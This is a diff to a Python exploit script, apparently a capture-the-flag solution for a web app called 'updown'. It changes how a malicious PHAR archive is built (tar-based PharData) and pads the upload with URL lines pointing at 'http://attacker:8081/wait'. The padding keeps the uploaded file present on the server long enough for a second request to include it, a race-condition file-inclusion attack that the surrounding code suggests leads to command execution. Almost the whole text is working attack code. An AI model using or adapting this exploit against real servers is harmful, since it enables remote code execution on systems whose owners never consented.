@@ -93,22 +93,23 @@ def b64(value):
 def php_phar(path, files):
     source = r'''
 <?php
-$archive = new Phar($argv[1]);
-$archive->startBuffering();
+$archive = new PharData($argv[1]);
 foreach (array_slice($argv, 2) as $item) {
     list($name, $file) = explode("=", $item, 2);
     $archive->addFromString($name, file_get_contents($file));
 }
-$archive->setStub("<?php __HALT_COMPILER(); ?>");
-$archive->stopBuffering();
 '''
+    tar_path = path + ".tar"
     php_file = "/tmp/updown-build-phar.php"
     with open(php_file, "w", encoding="utf-8") as handle:
         handle.write(source)
-    command = ["php", "-d", "phar.readonly=0", php_file, path]
+    command = ["php", php_file, tar_path]
     for name, filename in files.items():
         command.append(name + "=" + filename)
     subprocess.run(command, check=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE)
+    os.replace(tar_path, path)
+    with open(path, "ab") as handle:
+        handle.write(b"\n" + (b"http://attacker:8081/wait\n" * 24))
 
 def wait_upload_path(session, start_epoch, timeout=12):
     candidates = []
@@ -186,8 +187,8 @@ if (is_resource($process)) {
         phar_bytes = handle.read()
     assert len(phar_bytes) < 10000
 
-    # Slow legitimate URL checks keep the uploaded file alive while the second request includes it.
-    upload_body = "http://attacker:8081/wait\n" * 24
+    # The uploaded tar-based PHAR has trailing URL lines. The checker treats them as
+    # ordinary monitoring inputs, keeping the upload present while a second request includes it.
     upload_started = int(time.time())
     upload_thread = threading.Thread(
         target=lambda: session.post(
